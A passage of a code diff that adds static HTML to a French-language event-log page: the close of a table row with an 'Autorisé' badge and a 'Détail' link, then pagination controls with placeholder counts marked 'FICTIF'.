+              <svg width="10" height="10" viewBox="0 0 24 24" fill="currentColor"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41L9 16.17z"/></svg>
+              Autorisé
+            </span>
+          </td>
+          <td>
+            <a href="#" class="btn btn-ghost btn-sm">
+              <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg>
+              Détail
+            </a>
+          </td>
+        </tr>
+
+      </tbody>
+    </table>
+
+    <!-- PAGINATION -->
+    <div class="pagination">
+      <div class="pagination-info">
+        <!-- FICTIF -->
+        Page <strong>1</strong> sur <strong>47</strong> &mdash; <strong>462</strong> événements
+      </div>
+      <div class="pagination-controls">
+        <button class="page-btn" disabled>
+          <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="15 18 9 12 15 6"/></svg>
+          Précédent
+        </button>
+        <button class="page-btn current">1</button>
+        <button class="page-btn">2</button>
+        <button class="page-btn">3</button>
+        <span style="color:var(--text-dis);padding:0 4px;font-size:13px;">…</span>
+        <button class="page-btn">47</button>
+        <button class="page-btn">
+          Suivant
+          <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="9 18 15 12 9 6"/></svg>
+        </button>
+      </div>
+    </div>
+  </div>
+
+</main>
+
+</body>
+</html>
